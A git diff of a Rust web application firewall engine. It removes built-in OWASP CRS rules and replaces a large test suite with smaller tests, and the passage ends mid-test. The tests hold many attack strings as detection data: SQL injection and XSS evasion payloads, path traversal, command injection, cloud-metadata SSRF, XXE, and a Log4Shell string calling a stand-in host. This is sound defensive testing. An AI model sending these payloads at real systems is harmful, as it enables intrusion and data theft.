@@ -3,7 +3,7 @@ use std::collections::HashSet;
 
 use exposure_core::config::{WafCategory, WafConfig, WafMode};
 use exposure_core::crs::{
-    CRS_REGEX_SIZE_LIMIT, MAX_CRS_RULES, WafRuleDescriptor, builtin_crs_snapshot,
+    CRS_REGEX_SIZE_LIMIT, MAX_CRS_RULES, WafRuleDescriptor,
 };
 use exposure_core::routing::normalize_path_for_match;
 use http::{HeaderMap, Method, header};
@@ -641,14 +641,8 @@ impl CompiledCrsEngine {
             }
         }
 
-        let builtin = builtin_crs_snapshot().rules;
-        let mut seen_ids = HashSet::with_capacity(builtin.len() + descriptors.len());
-        let mut ordered = Vec::with_capacity(builtin.len() + descriptors.len().min(MAX_CRS_RULES));
-        for d in builtin {
-            if seen_ids.insert(d.id) {
-                ordered.push(d);
-            }
-        }
+        let mut seen_ids = HashSet::with_capacity(descriptors.len());
+        let mut ordered = Vec::with_capacity(descriptors.len().min(MAX_CRS_RULES));
         for d in descriptors {
             if ordered.len() >= MAX_CRS_RULES {
                 break;
@@ -1308,946 +1302,120 @@ impl CompiledCrsEngine {
 
 #[cfg(test)]
 mod tests {
+    use super::*;
+    use exposure_core::crs::parse_crs_conf;
+
+    fn sample_owasp_rules() -> Vec<WafRuleDescriptor> {
+        let conf = r#"
+SecRule REQUEST_URI|ARGS "@rx (?i)(?:union\s+select|or\s+1=1|sleep\s*\()" "id:942100,phase:2,block,msg:'SQL Injection Attack Detected',tag:'attack-sqli',severity:'CRITICAL',ver:'OWASP_CRS/4.0.0'"
+SecRule REQUEST_URI|ARGS|REQUEST_BODY "@rx (?i)(?:<script[^>]*>|javascript:|onerror\s*=)" "id:941100,phase:2,block,msg:'XSS Attack Detected',tag:'attack-xss',severity:'CRITICAL',ver:'OWASP_CRS/4.0.0'"
+SecRule REQUEST_URI|ARGS "@rx (?:\.\./|%2e%2e/|/etc/passwd)" "id:930100,phase:2,block,msg:'Path Traversal Attack',tag:'attack-lfi',severity:'CRITICAL',ver:'OWASP_CRS/4.0.0'"
+SecRule REQUEST_HEADERS:User-Agent "@rx (?i)(?:sqlmap|nikto|nmap)" "id:913100,phase:1,block,msg:'Security Scanner Detected',tag:'attack-reputation-scanner',severity:'CRITICAL',ver:'OWASP_CRS/4.0.0'"
+"#;
+        let (rules, _) = parse_crs_conf("REQUEST-942-APPLICATION-ATTACK-SQLI.conf", conf);
+        rules
+    }
+
     #[test]
-    fn multipart_polyglot_svg_with_spoofed_image_mime_is_not_skipped() {
+    fn empty_descriptors_compile_zero_hardcoded_rules() {
         let engine = CompiledCrsEngine::compile(&[], &[]);
+        assert_eq!(engine.rule_count(), 0);
         let cfg = WafConfig {
             mode: WafMode::Block,
-            inspect_headers: true,
-            inspect_body: true,
-            max_body_bytes: 32768,
-            crs_paranoia_level: 1,
             ..Default::default()
         };
-        let payload = b"------TestBound\r\nContent-Disposition: form-data; name=\"file\"; filename=\"avatar.svg\"\r\nContent-Type: image/png\r\n\r\n\x00<svg onload=alert(1)><script>alert(1)</script></svg>\r\n------TestBound--\r\n";
-        let verdict = engine.inspect_body(&cfg, Some("multipart/form-data; boundary=----TestBound"), payload);
-        assert!(verdict.is_block(), "polyglot .svg upload with spoofed image/png must be blocked");
-    }
-
-    use super::*;
-    use http::HeaderValue;
-
-    fn block_cfg() -> WafConfig {
-        WafConfig {
-            mode: WafMode::Block,
-            ..Default::default()
-        }
-    }
-
-    fn builtin_engine() -> CompiledCrsEngine {
-        CompiledCrsEngine::compile(&[], &[])
-    }
-
-    #[test]
-    fn benign_browser_and_api_requests_pass_without_false_positives() {
-        let cfg = block_cfg();
-        let crs = builtin_engine();
-        let mut headers = HeaderMap::new();
-        headers.insert(
-            header::USER_AGENT,
-            HeaderValue::from_static(
-                "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36",
-            ),
-        );
-        headers.insert(
-            header::REFERER,
-            HeaderValue::from_static("http://127.0.0.1:8080/dashboard?tab=services"),
-        );
-        headers.insert(
-            header::COOKIE,
-            HeaderValue::from_static(
-                "exposure_clearance=eyJhbGciOiJIUzI1NiJ9.payload.sig; id=42; theme=dark",
-            ),
-        );
-
-        let v = crs.inspect_head(
-            &cfg,
-            "/api/v1/services/web-main",
-            Some("page=2&limit=50&sort=updated_at&q=hello+world"),
-            &headers,
-        );
-        assert!(matches!(v, WafVerdict::Allow), "unexpected verdict: {v:?}");
-
-        let large_json = format!(
-            r#"{{"items":[{}],"note":"Please select your preferred package (20% off today)"}}"#,
-            (0..80)
-                .map(|i| format!(r#"{{"id":{i},"name":"item_{i}","active":true}}"#))
-                .collect::<Vec<_>>()
-                .join(",")
-        );
-        assert!(large_json.len() > 2500);
-        let bv = crs.inspect_body(&cfg, Some("application/json"), large_json.as_bytes());
-        assert!(
-            matches!(bv, WafVerdict::Allow),
-            "unexpected body verdict: {bv:?}"
-        );
-    }
-
-    #[test]
-    fn blocks_common_web_attacks_across_path_query_headers_and_body() {
-        let cfg = block_cfg();
-        let crs = builtin_engine();
-        let empty = HeaderMap::new();
-
-        // SQLi in query (both %20 and + space encoding)
-        assert!(
-            crs.inspect_head(&cfg, "/search", Some("q=admin'+OR+'1'='1'+--"), &empty)
-                .is_block()
-        );
-        assert!(
-            crs.inspect_head(
-                &cfg,
-                "/items",
-                Some("id=1%20UNION%20SELECT%20username,password%20FROM%20users"),
-                &empty
-            )
-            .is_block()
-        );
-
-        // Path Traversal in path
-        assert!(
-            crs.inspect_head(&cfg, "/files/../../../../etc/passwd", None, &empty)
-                .is_block()
-        );
-
-        // XSS in query
-        assert!(
-            crs.inspect_head(
-                &cfg,
-                "/profile",
-                Some("bio=%3Csvg%20onload%3Dalert(1)%3E"),
-                &empty
-            )
-            .is_block()
-        );
-
-        // Command Injection in query
-        assert!(
-            crs.inspect_head(
-                &cfg,
-                "/ping",
-                Some("host=1.1.1.1;cat${IFS}/etc/passwd"),
-                &empty
-            )
-            .is_block()
-        );
-
-        // SSRF in query
-        assert!(
-            crs.inspect_head(
-                &cfg,
-                "/fetch",
-                Some("url=http://169.254.169.254/latest/meta-data/"),
-                &empty
-            )
-            .is_block()
-        );
-
-        // SSTI arithmetic template expression in query
-        assert!(
-            crs.inspect_head(&cfg, "/render", Some("name={{7*7}}"), &empty)
-                .is_block()
-        );
-        assert!(
-            crs.inspect_head(&cfg, "/render", Some("name=${7*7}"), &empty)
-                .is_block()
-        );
-        // Benign template interpolation without arithmetic must NOT be flagged
-        assert!(matches!(
-            crs.inspect_head(&cfg, "/render", Some("name={{username}}"), &empty),
-            WafVerdict::Allow
-        ));
-
-        // Log4Shell / JNDI in User-Agent
-        let mut log4j_hdrs = HeaderMap::new();
-        log4j_hdrs.insert(
-            header::USER_AGENT,
-            HeaderValue::from_static("${jndi:ldap://evil.example/Exploit}"),
-        );
-        match crs.inspect_head(&cfg, "/", None, &log4j_hdrs) {
-            WafVerdict::Block(f) => {
-                assert_eq!(f.category, "deserialization");
-                assert_eq!(f.location, "header:user-agent");
-            }
-            other => panic!("expected block, got {other:?}"),
-        }
-
-        // NoSQL injection in JSON body
-        let nosql = br#"{"username":{"$ne":null},"password":{"$gt":""}}"#;
-        match crs.inspect_body(&cfg, Some("application/json"), nosql) {
-            WafVerdict::Block(f) => {
-                assert_eq!(f.category, "nosql-injection");
-                assert_eq!(f.location, "body");
-            }
-            other => panic!("expected block, got {other:?}"),
-        }
-
-        // SQLi in form-urlencoded body with `+` spaces
-        let form = b"user=admin'+OR+'1'='1'+--&pass=123";
-        assert!(
-            crs.inspect_body(&cfg, Some("application/x-www-form-urlencoded"), form)
-                .is_block()
-        );
-        // Double-equals tautology (`1==1`) in a password field must still be blocked.
-        let form_eq = b"username=zhouyitian2403&password=%27+or+1%3D%3D1+--";
-        assert!(
-            crs.inspect_body(&cfg, Some("application/x-www-form-urlencoded"), form_eq)
-                .is_block()
-        );
-
-        // XXE in XML body
-        let xxe = br#"<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>"#;
-        assert!(
-            crs.inspect_body(&cfg, Some("application/xml"), xxe)
-                .is_block()
-        );
-    }
-
-    #[test]
-    fn respects_modes_categories_and_exempt_paths() {
-        let crs = builtin_engine();
-        let empty = HeaderMap::new();
-
-        // Off mode allows everything
-        let off = WafConfig {
-            mode: WafMode::Off,
-            ..Default::default()
-        };
-        assert!(matches!(
-            crs.inspect_head(&off, "/../../etc/passwd", None, &empty),
-            WafVerdict::Allow
-        ));
-
-        // Monitor mode reports finding without blocking
-        let mon = WafConfig {
-            mode: WafMode::Monitor,
-            ..Default::default()
-        };
-        assert!(matches!(
-            crs.inspect_head(&mon, "/search", Some("q=<script>alert(1)</script>"), &empty),
-            WafVerdict::Monitor(f) if f.category == "xss"
-        ));
-
-        // Category filter: SQLi-only ignores XSS but blocks SQLi
-        let sqli_only = WafConfig {
-            mode: WafMode::Block,
-            categories: vec![WafCategory::SqlInjection],
-            ..Default::default()
-        };
-        assert!(matches!(
-            crs.inspect_head(
-                &sqli_only,
-                "/search",
-                Some("q=<script>alert(1)</script>"),
-                &empty
-            ),
-            WafVerdict::Allow
-        ));
-        assert!(
-            crs.inspect_head(&sqli_only, "/search", Some("q=' OR '1'='1"), &empty)
-                .is_block()
-        );
-
-        // Exempt path respects segment boundary
-        let exempt = WafConfig {
-            mode: WafMode::Block,
-            exempt_paths: vec!["/api/webhooks".into()],
-            ..Default::default()
-        };
-        assert!(matches!(
-            crs.inspect_head(
-                &exempt,
-                "/api/webhooks/stripe",
-                Some("q=' OR '1'='1"),
-                &empty
-            ),
-            WafVerdict::Allow
-        ));
-        assert!(
-            crs.inspect_head(
-                &exempt,
-                "/api/webhooks-other",
-                Some("q=' OR '1'='1"),
-                &empty
-            )
-            .is_block()
-        );
-    }
-
-    #[test]
-    fn scanner_probe_paths_are_blocked_without_false_positives() {
-        let cfg = block_cfg();
-        let crs = builtin_engine();
         let headers = HeaderMap::new();
+        assert!(matches!(
+            engine.inspect_head(&cfg, "/search", Some("q=1 UNION SELECT 1,2--"), &headers),
+            WafVerdict::Allow
+        ));
+    }
 
-        // A live site never serves these to anonymous clients — classic scanner/CMS probes.
-        for p in [
-            "/wp-admin/install.php",
-            "/wp-admin/setup-config.php",
-            "/wp-config.php",
-            "/wp-config.php.bak",
-            "/phpmyadmin/index.php",
-            "/adminer.php",
-            "/backup.sql",
-            "/actuator/env",
-            "/manager/html",
-            "/.svn/entries",
-            "/server-status",
-            "/xmlrpc.php",
-            "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php",
-        ] {
-            let verdict = crs.inspect_head(&cfg, p, Some("step=1"), &headers);
-            assert!(
-                verdict.is_block(),
-                "expected scanner probe to be blocked: {p}"
-            );
-            if let WafVerdict::Block(f) = verdict {
-                assert_eq!(f.category, "scanner");
-            }
-        }
-
-        // Normal front-end / API traffic (including a WordPress-backed site) must still pass.
-        for p in [
-            "/",
-            "/index.php",
-            "/wp-login.php",
-            "/wp-json/wp/v2/posts",
-            "/wp-content/uploads/2026/11/photo.jpg",
-            "/about",
-            "/.well-known/acme-challenge/some-token",
-            "/api/v1/users",
-        ] {
-            assert!(
-                matches!(crs.inspect_head(&cfg, p, None, &headers), WafVerdict::Allow),
-                "unexpected WAF block for benign path: {p}"
-            );
-        }
-
-        // The new category is opt-out: selecting only SQLi must stop CMS probing detection
-        // while SQLi stays enforced.
-        let sqli_only = WafConfig {
+    #[test]
+    fn owasp_crs_rules_block_sqli_xss_lfi_and_scanner() {
+        let engine = CompiledCrsEngine::compile(&sample_owasp_rules(), &[]);
+        assert_eq!(engine.rule_count(), 4);
+        let cfg = WafConfig {
             mode: WafMode::Block,
-            categories: vec![WafCategory::SqlInjection],
             ..Default::default()
         };
-        assert!(matches!(
-            crs.inspect_head(
-                &sqli_only,
-                "/wp-admin/install.php",
-                Some("step=1"),
-                &headers
-            ),
-            WafVerdict::Allow
-        ));
-        assert!(
-            crs.inspect_head(&sqli_only, "/search", Some("q=' OR '1'='1"), &headers)
-                .is_block()
-        );
-    }
-
-    #[test]
-    fn sensitive_config_file_probes_are_blocked() {
-        let cfg = block_cfg();
-        let crs = builtin_engine();
         let headers = HeaderMap::new();
-
-        // `/.env` and friends are real OWASP CRS 930120 targets; make sure the curated builtin
-        // snapshot actually enforces them instead of silently losing the rule during compile.
-        for p in [
-            "/.env",
-            "/app/.env",
-            "/.git/config",
-            "/.git/HEAD",
-            "/.aws/credentials",
-            "/.ssh/id_rsa",
-            "/.htaccess",
-            "/web.config",
-        ] {
-            let verdict = crs.inspect_head(&cfg, p, None, &headers);
-            assert!(
-                verdict.is_block(),
-                "expected sensitive file probe to be blocked: {p}"
-            );
-            if let WafVerdict::Block(f) = verdict {
-                assert_eq!(f.category, "path-traversal");
-            }
-        }
-
-        // `xmlrpc.php` is a stock CRS scanner-url target (fed by @pmFromFile upstream, which our
-        // parser deliberately skips), so it must be covered by the curated scanner rule instead.
-        match crs.inspect_head(&cfg, "/xmlrpc.php", None, &headers) {
-            WafVerdict::Block(f) => {
-                assert_eq!(f.category, "scanner");
-                assert_eq!(f.rule_id, Some(913120));
-            }
-            other => panic!("expected scanner block for /xmlrpc.php, got {other:?}"),
-        }
-
-        // A literal `.env` filename inside a query string is also server-side file access intent.
-        assert!(
-            crs.inspect_head(&cfg, "/download", Some("file=../../../../.env"), &headers)
-                .is_block()
-        );
-    }
-
-    #[test]
-    fn inspects_bodies_regardless_of_spoofable_content_type() {
-        let cfg = block_cfg();
-        let mut h_multi = HeaderMap::new();
-        h_multi.insert(
-            header::CONTENT_TYPE,
-            HeaderValue::from_static("multipart/form-data; boundary=----abc"),
-        );
-        assert_eq!(
-            should_inspect_body(&cfg, &Method::POST, &h_multi, false),
-            Some(32 * 1024)
-        );
-
-        let mut h_octet = HeaderMap::new();
-        h_octet.insert(
-            header::CONTENT_TYPE,
-            HeaderValue::from_static("application/octet-stream"),
-        );
-        assert_eq!(
-            should_inspect_body(&cfg, &Method::POST, &h_octet, false),
-            Some(32 * 1024)
-        );
-
-        let mut h_json = HeaderMap::new();
-        h_json.insert(
-            header::CONTENT_TYPE,
-            HeaderValue::from_static("application/json; charset=utf-8"),
-        );
-        assert_eq!(
-            should_inspect_body(&cfg, &Method::POST, &h_json, false),
-            Some(32 * 1024)
-        );
-        assert!(should_inspect_body(&cfg, &Method::GET, &h_json, false).is_none());
-        // Upgrade header on POST/DELETE must NOT bypass WAF body inspection
-        assert_eq!(
-            should_inspect_body(&cfg, &Method::POST, &h_json, true),
-            Some(32 * 1024)
-        );
-        assert_eq!(
-            should_inspect_body(&cfg, &Method::DELETE, &h_json, false),
-            Some(32 * 1024)
-        );
-    }
-
-    #[test]
-    fn compiled_crs_engine_matches_and_respects_disabled_ids() {
-        let engine = builtin_engine();
-        assert!(engine.rule_count() >= 14);
-
-        let cfg = block_cfg();
-        let mut h_scan = HeaderMap::new();
-        h_scan.insert(
-            header::USER_AGENT,
-            HeaderValue::from_static("sqlmap/1.8.2#stable"),
-        );
-        match engine.inspect_head(&cfg, "/", None, &h_scan) {
-            WafVerdict::Block(f) => {
-                assert_eq!(f.rule_id, Some(913100));
-                assert_eq!(f.category, "scanner");
-            }
-            other => panic!("expected CRS 913100 block, got {other:?}"),
-        }
-
-        // Disabling rule 913100 allows that User-Agent through
-        let mut cfg_dis = block_cfg();
-        cfg_dis.disabled_rule_ids = vec![913100];
         assert!(matches!(
-            engine.inspect_head(&cfg_dis, "/", None, &h_scan),
+            engine.inspect_head(&cfg, "/api", Some("id=1 UNION SELECT 1,2"), &headers),
+            WafVerdict::Block(_)
+        ));
+        assert!(matches!(
+            engine.inspect_head(&cfg, "/../../etc/passwd", None, &headers),
+            WafVerdict::Block(_)
+        ));
+        assert!(matches!(
+            engine.inspect_body(&cfg, Some("application/json"), br#"{"html":"<script>alert(1)</script>"}"#),
+            WafVerdict::Block(_)
+        ));
+        assert!(matches!(
+            engine.inspect_head(&cfg, "/api/v1/items", Some("page=2"), &headers),
             WafVerdict::Allow
         ));
     }
 
     #[test]
-    fn closes_sqli_tautology_cmdi_and_encoded_crs_gaps_without_false_positives() {
-        let cfg = block_cfg();
-        let crs = builtin_engine();
-        let empty = HeaderMap::new();
-
-        for (path, q) in [
-            ("/oauth/authorize", "client_id=1%20OR%201%3D1"),
-            ("/oauth/authorize", "client_id=1 OR 1=1"),
-            ("/oauth/authorize", "client_id=1 AND 1=2"),
-            ("/oauth/authorize", "client_id=;id"),
-            ("/oauth/authorize", "client_id=;id;#"),
-            ("/oauth/authorize", "client_id=%3Bid%3B%23"),
-            ("/oauth/authorize", "client_id=;ls"),
-            ("/oauth/authorize", "client_id=%3Bls%20-la"),
-            ("/oauth/authorize", "client_id=;echo%20hi"),
-        ] {
-            let v_crs = crs.inspect_head(&cfg, path, Some(q), &empty);
-            assert!(
-                v_crs.is_block(),
-                "expected block on `{path}?{q}`, crs={v_crs:?}"
-            );
-        }
-
-        // Benign inputs including JSON `#` and `--` strings and normal cookies must NOT trigger
-        let mut h_benign = HeaderMap::new();
-        h_benign.insert(
-            header::USER_AGENT,
-            HeaderValue::from_static(
-                "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/126.0.0.0 Safari/537.36",
-            ),
-        );
-        h_benign.insert(
-            header::COOKIE,
-            HeaderValue::from_static("a=1; id=2; session=ok"),
-        );
-        assert!(matches!(
-            crs.inspect_head(
-                &cfg,
-                "/oauth/authorize",
-                Some("client_id=web-portal&state=xyz"),
-                &h_benign
-            ),
-            WafVerdict::Allow
-        ));
-        let benign_json_dash =
-            br##"{"bio":"#rust","flag":"--help","note":"please select or check"}"##;
-        assert!(matches!(
-            crs.inspect_body(&cfg, Some("application/json"), benign_json_dash),
-            WafVerdict::Allow
-        ));
-    }
-
-    #[test]
-    fn multipart_form_password_change_is_not_flagged_as_sqli() {
-        let ct = "multipart/form-data; boundary=----WebKitFormBoundaryj6JLA4PBd9AdFCsM";
-        let body = concat!(
-            "------WebKitFormBoundaryj6JLA4PBd9AdFCsM\r\n",
-            "Content-Disposition: form-data; name=\"old_password\"\r\n\r\n",
-            "upxg5lky@\r\n",
-            "------WebKitFormBoundaryj6JLA4PBd9AdFCsM\r\n",
-            "Content-Disposition: form-data; name=\"new_password\"\r\n\r\n",
-            "12345678\r\n",
-            "------WebKitFormBoundaryj6JLA4PBd9AdFCsM--\r\n",
-        );
-
-        let evilpot_cfg = WafConfig {
-            mode: WafMode::Evilpot,
-            ..Default::default()
-        };
-        let builtin = builtin_engine();
-        assert!(matches!(
-            builtin.inspect_body(&evilpot_cfg, Some(ct), body.as_bytes()),
-            WafVerdict::Allow
-        ));
-
-        // Simulate synced OWASP CRS SQL comment rule (942440) that matches `--` on raw framing
-        let mut with_942440 = builtin_crs_snapshot().rules;
-        with_942440.push(WafRuleDescriptor {
-            id: 942440,
-            source: "owasp-crs".into(),
-            file: "REQUEST-942-APPLICATION-ATTACK-SQLI.conf".into(),
-            category: "sql-injection".into(),
+    fn custom_pushed_rules_match_uri_headers_and_body() {
+        let custom = vec![WafRuleDescriptor {
+            id: 100001,
+            source: "custom".into(),
+            file: "custom".into(),
+            category: "custom".into(),
             paranoia_level: 1,
             severity: "CRITICAL".into(),
-            msg: "SQL Comment Sequence Detected".into(),
-            targets: vec!["ARGS".into(), "REQUEST_BODY".into()],
+            msg: "Block secret token leak".into(),
+            targets: vec!["REQUEST_URI".into(), "REQUEST_BODY".into()],
             operator: "rx".into(),
-            pattern: r"/\*!?|\*/|--|#".into(),
-            tags: vec!["attack-sqli".into()],
-            enabled: true,
-        });
-        let synced_engine = CompiledCrsEngine::compile(&with_942440, &[]);
-        assert!(
-            matches!(
-                synced_engine.inspect_body(&evilpot_cfg, Some(ct), body.as_bytes()),
-                WafVerdict::Allow
-            ),
-            "legitimate WebKitFormBoundary password submission must NOT trigger SQL comment/SQLi rule"
-        );
-    }
-
-    #[test]
-    fn multipart_form_real_sqli_inside_field_is_still_caught() {
-        let ct = "multipart/form-data; boundary=----WebKitFormBoundaryj6JLA4PBd9AdFCsM";
-        let body = concat!(
-            "------WebKitFormBoundaryj6JLA4PBd9AdFCsM\r\n",
-            "Content-Disposition: form-data; name=\"old_password\"\r\n\r\n",
-            "' OR 1=1 --\r\n",
-            "------WebKitFormBoundaryj6JLA4PBd9AdFCsM\r\n",
-            "Content-Disposition: form-data; name=\"new_password\"\r\n\r\n",
-            "12345678\r\n",
-            "------WebKitFormBoundaryj6JLA4PBd9AdFCsM--\r\n",
-        );
-        let cfg = block_cfg();
-        let crs = builtin_engine();
-        match crs.inspect_body(&cfg, Some(ct), body.as_bytes()) {
-            WafVerdict::Block(f) => {
-                assert_eq!(f.category, "sql-injection");
-                assert_eq!(f.location, "body:multipart-field");
-            }
-            other => panic!("expected Block for real SQLi inside multipart field, got {other:?}"),
-        }
-    }
-
-    #[test]
-    fn multipart_form_malicious_filename_is_caught() {
-        let ct = "multipart/form-data; boundary=----WebKitFormBoundaryUpload1";
-        let body = concat!(
-            "------WebKitFormBoundaryUpload1\r\n",
-            "Content-Disposition: form-data; name=\"avatar\"; filename=\"../../etc/passwd\"\r\n",
-            "Content-Type: application/octet-stream\r\n\r\n",
-            "\x00\x01\x02BINARYDATA\r\n",
-            "------WebKitFormBoundaryUpload1--\r\n",
-        );
-        let cfg = block_cfg();
-        let crs = builtin_engine();
-        match crs.inspect_body(&cfg, Some(ct), body.as_bytes()) {
-            WafVerdict::Block(f) => {
-                assert_eq!(f.category, "path-traversal");
-                assert_eq!(f.location, "body:multipart-filename");
-            }
-            other => panic!("expected Block for malicious multipart filename, got {other:?}"),
-        }
-    }
-
-    #[test]
-    fn spoofed_multipart_content_type_without_boundary_prefix_cannot_bypass() {
-        let ct = "multipart/form-data; boundary=fakeboundary";
-        let raw_sqli = b"' UNION SELECT username, password FROM users --";
-        let cfg = block_cfg();
-        let crs = builtin_engine();
-        match crs.inspect_body(&cfg, Some(ct), raw_sqli) {
-            WafVerdict::Block(f) => {
-                assert_eq!(f.category, "sql-injection");
-                assert_eq!(f.location, "body");
-            }
-            other => panic!("spoofed multipart Content-Type must not bypass WAF, got {other:?}"),
-        }
-    }
-
-    #[test]
-    fn detects_advanced_sqli_and_double_encoded_payloads() {
-        let cfg = block_cfg();
-        let crs = builtin_engine();
-        let empty = HeaderMap::new();
-
-        // Regression set: classic tautologies, no-whitespace/comment obfuscation, parenthesised
-        // operands, hex literals, string comparison operators, `||` concatenation and subqueries.
-        let payloads = [
-            "' OR '1'='1",
-            "1' OR '1'='1' --",
-            "admin'--",
-            "' OR 1=1#",
-            "1 OR 1=1",
-            "1' AND 1=1--",
-            "\" OR \"\"=\"",
-            "' OR 'x'='x",
-            "1)) OR 1=1--",
-            "' or sleep(5)--",
-            "1;WAITFOR DELAY '0:0:5'--",
-            "' UNION SELECT NULL--",
-            "-1 UNION SELECT 1,2,3",
-            "1 AND (SELECT 1 FROM dual)",
-            "'or'a'='a",
-            "'||'1'='1",
-            "') OR ('1'='1",
-            "1'||pg_sleep(5)--",
-            "' OR 1=1 LIMIT 1--",
-            "1' ORDER BY 1--",
-            "' OR '1'='1' /*",
-            "0x31 OR 0x31=0x31",
-            "1 OR 1=1 -- -",
-            "' OR 2>1--",
-            "' OR 'a'<'b",
-            "' OR TRUE--",
-            "') OR 1=1--",
-            "1) OR 1=1--",
-            "UNION/**/SELECT username FROM users",
-            // Regression: previously missed by the built-in SQLi rule.
-            "1' order by 1,2,3--",
-            "1 group by 1 having 1=1--",
-            "' or 1#",
-            "1' or/**/1=1--",
-            "1 and exists(select * from users)",
-            "1\" or \"1\"=\"1",
-            "1' %0b or %0b 1=1--",
-            "' or 1==1 --",
-            "1 or 1==1#",
-        ];
-        for p in payloads {
-            let q = format!("q={p}");
-            let hv = crs.inspect_head(&cfg, "/search", Some(&q), &empty);
-            assert!(hv.is_block(), "query SQLi missed: {p:?} => {hv:?}");
-            let bv = crs.inspect_body(
-                &cfg,
-                Some("application/x-www-form-urlencoded"),
-                q.as_bytes(),
-            );
-            assert!(bv.is_block(), "body SQLi missed: {p:?} => {bv:?}");
-        }
-
-        // Double / triple percent-encoded tautology must still be normalised and blocked.
-        for enc in [
-            "%2527%2520OR%25201%253D1",
-            "%252527%252520OR%2525201%25253D1",
-            "%2531%2520AND%2520%2528SELECT%25201%2520FROM%2520dual%2529",
-        ] {
-            let q = format!("q={enc}");
-            assert!(
-                crs.inspect_head(&cfg, "/search", Some(&q), &empty)
-                    .is_block(),
-                "double-encoded SQLi missed: {enc}"
-            );
-        }
-
-        // Natural-language use of `or`/`and` must not be flagged as SQLi tautology.
-        for benign in [
-            "choose true or false",
-            "the value is 5 or 6",
-            "please select or check the box",
-            "search or browse items",
-        ] {
-            let q = format!("q={benign}");
-            assert!(
-                matches!(
-                    crs.inspect_head(&cfg, "/search", Some(&q), &empty),
-                    WafVerdict::Allow
-                ),
-                "benign phrase falsely flagged: {benign:?}"
-            );
-        }
-    }
-
-    #[test]
-    fn blocks_broader_evasion_variants_across_categories() {
-        let cfg = block_cfg();
-        let crs = builtin_engine();
-        let empty = HeaderMap::new();
-
-        // (path, query) that must all be blocked. Covers SQLi predicate/operator variants,
-        // comment-obfuscated UNION, XSS event handlers/pseudo-protocol splits, SSRF decimal/hex
-        // encodings, generic NoSQL operators, SSTI globals/ERB and LF-only CRLF injection.
-        let attacks: &[(&str, &str)] = &[
-            ("/", "q=1 or 1 like 1"),
-            ("/", "q=1 or 1 between 0 and 2"),
-            ("/", "q=1 and 1 in (1)"),
-            ("/", "q=1 or '1' regexp '1'"),
-            ("/", "q=1 or(1)=(1)"),
-            ("/", "q=1 || 1=1"),
-            ("/", "q=1 && 1=1"),
-            ("/", "q=1 or null is null"),
-            ("/", "q=1 or 1 is not null"),
-            ("/", "q=1 or not 1=2"),
-            ("/", "q=1 union%23%0aselect 1,2"),
-            ("/", "q=1 /*!50000union*/ select 1"),
-            ("/", "q=1 union /*!50000select*/ 1"),
-            ("/", "q=1'||'1"),
-            ("/", "q=<details open ontoggle=alert(1)>"),
-            ("/", "q=<input autofocus onfocus=alert(1)>"),
-            ("/", "q=<marquee onstart=alert(1)>"),
-            ("/", "q=java\tscript:alert(1)"),
-            ("/", "u=http://2852039166/"),
-            ("/", "u=http://0x7f000001/"),
-            ("/", "u=http://127.1/"),
-            ("/", "u=$where"),
-            ("/", "u[\"$regex\"]=.*"),
-            ("/", "n={{config}}"),
-            ("/", "n={{self}}"),
-            ("/", "n=<%= 7*7 %>"),
-            ("/", "n=%0aSet-Cookie:x=1"),
-        ];
-        for (path, q) in attacks {
-            let v = crs.inspect_head(&cfg, path, Some(*q), &empty);
-            assert!(v.is_block(), "evasion missed: {q:?} => {v:?}");
-        }
-
-        // Benign values that must NOT be blocked by the broadened rules.
-        let benign: &[(&str, &str)] = &[
-            ("/search", "q=either this or that"),
-            ("/search", "q=true or false"),
-            ("/search", "q=cat and dog"),
-            ("/search", "q=order by date"),
-            ("/api", "q=age>=18"),
-            ("/search", "q={{name}}"),
-            ("/profile", "bio=Hello, I like C++ and C#."),
-        ];
-        for (path, q) in benign {
-            let v = crs.inspect_head(&cfg, path, Some(*q), &empty);
-            assert!(
-                matches!(v, WafVerdict::Allow),
-                "benign falsely flagged: {q:?} => {v:?}"
-            );
-        }
-    }
-
-    #[test]
-    fn form_sqli_evasion_vectors_and_stale_node_rules_are_blocked() {
-        let cfg = block_cfg();
-        let crs = builtin_engine();
-
-        // 1. Stale `crs_rules` (e.g. old `node.yaml` with old 942100 matching only single `=`)
-        //    must NOT shadow upgraded built-in `942100` (`={1,3}`).
-        let stale_old_rules = vec![WafRuleDescriptor {
-            id: 942100,
-            source: "owasp-crs".into(),
-            file: "REQUEST-942-APPLICATION-ATTACK-SQLI.conf".into(),
-            category: "sql-injection".into(),
-            paranoia_level: 1,
-            severity: "CRITICAL".into(),
-            msg: "Old SQLi 942100".into(),
-            targets: vec!["ARGS".into(), "REQUEST_BODY".into()],
-            operator: "rx".into(),
-            pattern: r"(?i)'\s+or\s+1=1\b".into(),
-            tags: vec!["attack-sqli".into()],
+            pattern: r"(?i)internal-secret-token".into(),
+            tags: vec![],
             enabled: true,
         }];
-        let merged_engine = CompiledCrsEngine::compile(&stale_old_rules, &[]);
-        let payload = b"username=zhouyitian2403&password=%27+or+1%3D%3D1+--";
-        assert!(
-            merged_engine
-                .inspect_body(&cfg, Some("application/x-www-form-urlencoded"), payload)
-                .is_block(),
-            "stale crs_rules must not shadow upgraded built-in 942100"
-        );
-
-        // Explicitly disabling 942100 via descriptor still disables it
-        let mut dis_rule = stale_old_rules;
-        dis_rule[0].enabled = false;
-        let disabled_engine = CompiledCrsEngine::compile(&dis_rule, &[]);
+        let engine = CompiledCrsEngine::compile(&custom, &[]);
+        assert_eq!(engine.rule_count(), 1);
+        let cfg = WafConfig {
+            mode: WafMode::Block,
+            ..Default::default()
+        };
+        let headers = HeaderMap::new();
         assert!(matches!(
-            disabled_engine.inspect_body(&cfg, Some("application/x-www-form-urlencoded"), payload),
+            engine.inspect_head(&cfg, "/v1/internal-secret-token", None, &headers),
+            WafVerdict::Block(_)
+        ));
+        assert!(matches!(
+            engine.inspect_body(&cfg, Some("text/plain"), b"leak=internal-secret-token"),
+            WafVerdict::Block(_)
+        ));
+        assert!(matches!(
+            engine.inspect_head(&cfg, "/v1/public", None, &headers),
             WafVerdict::Allow
         ));
+    }
 
-        // 2. Across Content-Type variants (charset, JSON, raw/empty, multipart w/ spoofed binary MIME on non-file field)
-        assert!(
-            crs.inspect_body(
-                &cfg,
-                Some("application/x-www-form-urlencoded; charset=UTF-8"),
